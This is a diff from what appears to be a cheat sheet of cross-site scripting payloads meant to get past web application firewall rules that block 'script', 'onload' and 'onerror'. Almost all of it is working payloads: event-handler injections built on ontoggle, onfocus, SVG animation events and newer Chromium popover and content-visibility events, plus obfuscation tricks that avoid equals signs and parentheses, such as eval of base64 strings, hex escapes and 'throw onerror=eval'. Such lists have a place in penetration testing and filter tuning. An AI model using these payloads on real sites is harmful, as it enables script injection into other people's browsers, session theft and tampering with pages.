@@ -5,13 +5,18 @@
 When WAF rules specifically block `script`, `onload=`, `onerror=`:
 
 - **Focus / Animation / Scroll / State Events (zero `onload`/`onerror`)**:
-  - `"><details open ontoggle=top['al'+'ert'](1)>`
-  - `"><input autofocus onfocus=window['eval'](atob('...'))>`
-  - `"><select autofocus onfocus=document.title='XSS-MARKER'>`
-  - `"><textarea autofocus onfocus=...>`
-  - `"><marquee onstart=...>` / `"><svg><animate onbegin=... attributeName=x dur=1s>`
-  - `"><svg><set onbegin=...>`
-  - Modern Chromium (Chrome 114+): `"><div style="content-visibility:auto" oncontentvisibilityautostatechange=...>`, `<div popover id=x></div><button popovertarget=x onbeforetoggle=...>`, `onscrollend`
+```html
+"><details open ontoggle=top['al'+'ert'](1)>
+"><input autofocus onfocus=window['eval'](atob('...'))>
+"><select autofocus onfocus=document.title='XSS-MARKER'>
+"><textarea autofocus onfocus=...>
+"><marquee onstart=...>
+"><svg><animate onbegin=... attributeName=x dur=1s>
+"><svg><set onbegin=...>
+"><div style="content-visibility:auto" oncontentvisibilityautostatechange=...>
+<div popover id=x></div><button popovertarget=x onbeforetoggle=...>
+```
+  (Chromium 114+ also supports `oncontentvisibilityautostatechange`, `popovertarget`/`onbeforetoggle`, and `onscrollend`.)
 - **No-Equals (`=`) & No-Parentheses (`()`)**:
   - Template literals: `top['al\x65rt']`\`1\``
   - `onerror=alert\x281\x29` -> or `throw onerror=eval,'=1'` / `window.location='javascript:...'`
